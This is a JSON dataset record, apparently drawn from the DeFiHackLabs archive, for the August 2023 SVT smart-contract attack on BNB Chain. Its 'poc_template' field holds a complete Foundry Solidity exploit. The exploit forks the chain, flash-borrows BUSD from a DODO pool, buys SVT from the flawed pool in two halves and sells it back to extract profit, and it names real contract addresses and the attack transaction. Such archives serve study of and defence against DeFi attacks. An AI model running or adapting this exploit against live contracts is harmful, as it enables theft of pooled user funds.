@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20230801_svt",
+  "slug": "svt_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "SVT",
+  "attack_date": "2023-08-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "SVT - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/Phalcon_xyz/status/1695285435671392504?s=20\n// @TX\n// https://bscscan.com/tx/0xf2a0c957fef493af44f55b201fbc6d82db2e4a045c5c856bfe3d8cb80fa30c12\n\ninterface ISVTpool {\n    function buy(\n        uint256 amount\n    ) external;\n    function sell(\n        uint256 amount\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 BUSD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 SVT = IERC20(0x657334B4FF7bDC4143941B1F94301f37659c6281);\n    ISVTpool pool = ISVTpool(0x2120F8F305347b6aA5E5dBB347230a8234EB3379);\n    address dodo = 0xFeAFe253802b77456B4627F8c2306a9CeBb5d681;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 31_178_238 - 1);\n    }\n\n    function testExploit() public {\n        BUSD.approve(address(pool), type(uint256).max);\n        SVT.approve(address(pool), type(uint256).max);\n        uint256 flash_amount = BUSD.balanceOf(dodo);\n        DVM(dodo).flashLoan(0, flash_amount, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\"[End] Attacker BUSD balance after exploit\", BUSD.balanceOf(address(this)), 18);\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        // Buy SVT with BUSD\n        uint256 amount = BUSD.balanceOf(address(this));\n        pool.buy(amount / 2);\n        uint256 svtBalance1 = SVT.balanceOf(address(this));\n        pool.buy(amount - amount / 2);\n        uint256 svtBalance2 = SVT.balanceOf(address(this)) - svtBalance1;\n        console2.log(svtBalance2);\n        console2.log(svtBalance1);\n        // Sell SVT for BUSD\n        pool.sell(svtBalance2);\n        pool.sell(SVT.balanceOf(address(this)) * 62 / 100);\n\n        BUSD.transfer(dodo, quoteAmount);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-08/SVT_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/Phalcon_xyz/status/1695285435671392504?s=20",
+      "https://bscscan.com/tx/0xf2a0c957fef493af44f55b201fbc6d82db2e4a045c5c856bfe3d8cb80fa30c12"
+    ]
+  }
+}
